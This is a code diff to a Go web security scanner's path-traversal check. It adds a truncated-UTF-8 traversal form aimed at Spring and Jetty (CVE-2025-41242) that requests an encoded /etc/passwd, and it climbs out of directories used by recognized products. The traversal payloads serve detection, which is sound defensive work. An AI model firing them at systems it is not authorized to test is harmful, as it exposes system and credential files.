@@ -9,6 +9,7 @@ import (
 	"strings"
 
 	"github.com/adcaudill/yawast2/internal/engine"
+	"github.com/adcaudill/yawast2/internal/facts"
 	"github.com/adcaudill/yawast2/internal/httpx"
 	"github.com/adcaudill/yawast2/internal/inject"
 	"github.com/adcaudill/yawast2/internal/stack"
@@ -43,7 +44,15 @@ var staticClimbs = []struct{ name, up, slash, detour string }{
 	// Overlong UTF-8 dots, which a decoder that accepts them reads as "."
 	// (GlassFish 4.1's admin console resources, CVE-2017-1000028).
 	{"overlong-utf8-dots", "%c0%ae%c0%ae/", "/", ""},
+	// UTF-8 characters whose low bytes spell .%u002e, sent as written:
+	// Spring's static resource decoder keeps only the low bytes, and Jetty
+	// resolves the result to .. (CVE-2025-41242). Java only; the file's
+	// last letter is encoded, as Spring's matcher decodes only a path that
+	// holds an escape.
+	{truncatedUTF8, "阮严灵丰丰甲来/", "/", ""},
 }
+
+const truncatedUTF8 = "truncated-utf8"
 
 // staticDefaults are directories servers commonly map to static files,
 // tried after the site's own.
@@ -87,12 +96,20 @@ func (StaticTraversal) Meta() engine.Meta {
 var apacheAliases = []string{"/cgi-bin", "/icons"}
 
 // staticPrefixes are the directories to climb out of: the root; Apache's
-// aliases where the server is Apache httpd; the site's own (from its
-// files); and the usual static ones the server doesn't answer 404 for.
+// aliases where the server is Apache httpd; those of the products the scan
+// recognized (internal/endpoints: Grafana's plugins, Flink's logs), which
+// nothing links to; the site's own (from its files); and the usual static
+// ones the server doesn't answer 404 for.
 func staticPrefixes(ctx context.Context, env *engine.Env) []string {
 	out := []string{""}
 	if stack.Of(env).Shows(stack.Server, "apache") {
 		out = append(out, apacheAliases...)
+	}
+	// Directories the recognized products serve files from (the catalog).
+	for _, d := range engine.Slice(env.KB, facts.ProductDirs) {
+		if d = strings.TrimSuffix(d, "/"); !slices.Contains(out, d) {
+			out = append(out, d)
+		}
 	}
 	own := len(out)
 	cands := aliasCandidates(env)
@@ -196,10 +213,14 @@ func (StaticTraversal) Run(ctx context.Context, env *engine.Env) error {
 		env.Emit(*f)
 		return nil
 	}
+	java := stack.Of(env).Shows(stack.Language, "java")
 	for _, prefix := range staticPrefixes(ctx, env) {
 		for _, c := range staticClimbs {
 			if err := ctx.Err(); err != nil {
 				return err
+			}
+			if c.name == truncatedUTF8 && !java {
+				continue
 			}
 			for _, t := range []struct {
 				file string
@@ -208,7 +229,11 @@ func (StaticTraversal) Run(ctx context.Context, env *engine.Env) error {
 				if t.re == inject.WinINI && c.name != "plain" && c.name != "encoded-slash" && c.name != "backslash" {
 					continue // Windows: the forms its servers have shown
 				}
-				raw := prefix + "/" + c.detour + strings.Repeat(c.up, staticDepth) + t.file
+				file := t.file
+				if c.name == truncatedUTF8 {
+					file = "etc/passw%64"
+				}
+				raw := prefix + "/" + c.detour + strings.Repeat(c.up, staticDepth) + file
 				req, err := http.NewRequestWithContext(ctx, http.MethodGet, env.Target.Scheme+"://"+env.Target.Host+"/", nil)
 				if err != nil {
 					return nil
